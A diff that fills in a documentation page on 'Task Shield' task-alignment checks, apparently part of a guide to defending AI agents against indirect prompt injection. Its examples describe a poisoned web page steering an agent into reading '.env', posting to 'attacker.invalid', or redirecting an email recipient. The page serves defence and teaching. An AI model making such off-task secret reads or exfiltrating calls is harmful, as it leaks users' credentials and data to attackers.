@@ -1,50 +1,61 @@
-<!-- asp:meta id=K12 level=301 status=planned last_reviewed=never template=technique -->
+<!-- asp:meta id=K12 level=301 status=draft last_reviewed=2026-11 template=technique -->
 # Task-alignment checks (e.g., Task Shield)
 
-> **ASP-K12** · 🔴 301 · Family: detection · Maturity: (🧪 research · 🔧 emerging · ✅ production) · Status: 🚧 Planned · Last reviewed: —
-
-<!-- asp:planned-outline:start (delete this block once the page is written) -->
-> [!NOTE]
-> **Planned outline.** This page is a stub. Want to write it? See [CONTRIBUTING.md](../../CONTRIBUTING.md).
->
-> - **Covers:** verifying each action serves the user's task
-> - **Diagrams:** alignment check loop
-> - **Related:** L02
-<!-- asp:planned-outline:end -->
+> **ASP-K12** · 🔴 301 · Family: detection · Maturity: 🔧 emerging · Status: ✍️ Draft · Last reviewed: 2026-11
 
 ## The intuition
 
-<!-- One paragraph a newcomer can follow. -->
+The user asked the agent: *"Summarize this product review page."* Halfway through, the agent tries to call `read_file(".env")` or `http_post("attacker.invalid")`. Even without inspecting raw injection signatures, **does reading `.env` advance summarizing a webpage?** No. **Task-alignment checks** (such as **Task Shield**) add an independent verifier right at tool invocation that reads **strictly the user's original goal + proposed tool call** (never seeing the untrusted webpage text!) and rejects unrelated actions (`Lab L02`).
 
 ## The picture
 
 ```mermaid
 flowchart LR
+    classDef trusted fill:#dafbe1,stroke:#1a7f37,color:#116329
+    classDef untrusted fill:#ffebe9,stroke:#cf222e,color:#82071e
     classDef control fill:#fff8c5,stroke:#9a6700,color:#4d2d00
-    In["Input"] --> T["Technique"]:::control --> Out["Outcome"]
+
+    Task["🟩 Clean Original User Task<br/>'Summarize page X'"]:::trusted --> Judge["🟨 Task-Alignment Checker<br/>(NEVER sees untrusted doc!)"]:::control
+    Web["🟥 Poisoned Web Doc"]:::untrusted --> Agent["🧠 Main Agent"]:::untrusted
+    Agent -->|"Proposes suspicious call:<br/>send_email / fetch_secret"| Judge
+    Judge -->|"Unrelated to user task!"| Block["🛡️ Action Rejected"]:::untrusted
+    Judge -->|"Directly serves task"| Exec["🟩 Execute Tool"]:::trusted
+    linkStyle 3 stroke:#cf222e,stroke-width:3px
+    linkStyle 4 stroke:#1a7f37,stroke-width:2px
 ```
+
+Keeping untrusted page content out of the alignment checker ensures an attacker cannot argue its way past the judge while cleanly spotting off-task tool excursions.
 
 ## How it works
 
-<!-- Mechanism. Pseudo-code where it helps. -->
+### Task Shield workflow (`arXiv:2412.16682`, practiced in `Lab L02`)
+
+1. **Snapshot original user intent cleanly on turn 0:** Save `user_goal = "Summarize example.com/article"`.
+2. **Intercept every candidate tool call before execution:** Receive `(tool_name, arguments)` proposed by the main reasoning loop.
+3. **Evaluate alignment in isolation (`no untrusted tool output in verifier context`):**
+   - Ask a deterministic rule (`allowed_tools_for_intent` in `Lab L02`) or a quarantined alignment check: *"Is calling `send_email(to=...)` strictly necessary to achieve `user_goal`?"*
+4. **Deny non-aligned excursions cleanly:** Refuse unrelated writes, secret reads, or outbound posts without executing them.
 
 ## What it stops — and what it doesn't
 
 | Stops | Does not stop |
 |---|---|
-|  |  |
+| Off-topic tool hijacks (`summarize web doc` → `read .env` / `send_email`, `Lab L02`) | **On-topic parameter hijack:** if the user asked *"Email my boss whatever address is on this contact page"* (`email` *is* task-aligned!), changing the `recipient` to `attacker.invalid` still looks aligned unless paired with `K07` / `K13` / `D06` |
+| Sideways goal drifts caused by indirect injections inside long agent traces | Probabilistic alignment-judge errors if implemented purely via a small LLM rather than deterministic allowlists (`T02`) |
 
 ## Costs & trade-offs
 
-<!-- Latency, utility loss, false positives, engineering effort. -->
+- **Deterministic vs. LLM-based task checking:** Using a deterministic task-menu/allowlist (`Action-Selector`, `D02`, `Lab L02`) is free and unbypassable, whereas invoking a judge LLM per step adds latency and remains probabilistic.
+- **Pair cleanly:** Works best combined with **Spotlighting (`K01`)** on inputs (`Lab L02`) and **Session Tainting (`K13`)** on sinks (`Lab L04`).
 
 ## Where it comes from
 
-<!-- Paper(s) and reference implementations. Several, not one. Verified citations only. -->
+- **Primary paper:** Feiran Jia, Tong Wu, Xin Qin, Anna Squicciarini, *"The Task Shield: Enforcing Task Alignment to Defend Against Indirect Prompt Injection in LLM Agents"*, `arXiv:2412.16682`, Dec 2024 (`https://arxiv.org/abs/2412.16682`).
 
 ## Related techniques
 
-<!-- Links to other K pages and D pattern pages. -->
+- [K01 · Spotlighting](K01-spotlighting.md) · [K11 · MELON](K11-melon.md) · [K09 · Progent](K09-progent.md)
+- [Lab L02 · Poisoned web page](../../labs/L02-poisoned-web-page/README.md)
 
 ---
 [⬅ Back to Part 7B](README.md) · [🏠 Home](../../README.md)
